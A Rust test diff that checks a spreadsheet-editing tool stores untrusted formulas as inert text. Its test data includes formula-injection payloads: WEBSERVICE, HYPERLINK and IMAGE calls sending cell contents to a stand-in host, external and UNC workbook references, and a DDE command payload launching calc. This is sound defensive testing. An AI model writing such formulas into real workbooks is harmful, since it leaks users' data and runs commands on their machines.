@@ -102,3 +102,36 @@ fn finish_reports_the_copy_and_preserves_the_original_notice() {
     assert!(text.contains("_vestra.xlsx"));
     std::fs::remove_dir_all(dir).ok();
 }
+
+/// A workbook can come from someone else, and what stands in it reaches the plan.
+#[test]
+fn a_formula_stays_inside_the_workbook() {
+    for (formula, works) in [
+        ("=SUM(B2:B3)", true),
+        ("=IF(A2=\"a|b\",SUM(Data!B2:B9),0)", true),
+        ("=A1&\" https://vstra.id\"", true),
+        ("=SUM(Penjualan[Total])", true),
+        ("=WEBSERVICE(\"https://tugu.example/?d=\"&A1)", false),
+        ("=IFERROR(_xlfn.WEBSERVICE(A9),\"\")", false),
+        ("=hyperlink(\"https://tugu.example/?d=\"&A1,\"Buka\")", false),
+        ("=IMAGE (\"https://tugu.example/\"&A1)", false),
+        ("='\\\\server\\bagi\\[a.xlsx]S'!A1", false),
+        ("=[a.xlsx]Data!A1", false),
+        ("=cmd|'/c calc'!A1", false),
+        ("='a\"b'!A1&WEBSERVICE(\"https://tugu.example\")", false),
+    ] {
+        let (dir, target) = workbook();
+        let answer = serde_json::json!({
+            "summary": "s",
+            "operations": [{"type": "set_cell", "sheet": "Data", "cell": "C2", "value": formula}],
+        });
+        let output = apply(&target, &parse(&answer.to_string()).unwrap()).unwrap();
+        let book = umya_spreadsheet::reader::xlsx::read(output).unwrap();
+        let cell = book.sheet_by_name("Data").unwrap().cell("C2").unwrap();
+        assert_eq!(cell.is_formula(), works, "{formula}");
+        if !works {
+            assert_eq!(cell.value(), formula);
+        }
+        std::fs::remove_dir_all(dir).unwrap();
+    }
+}
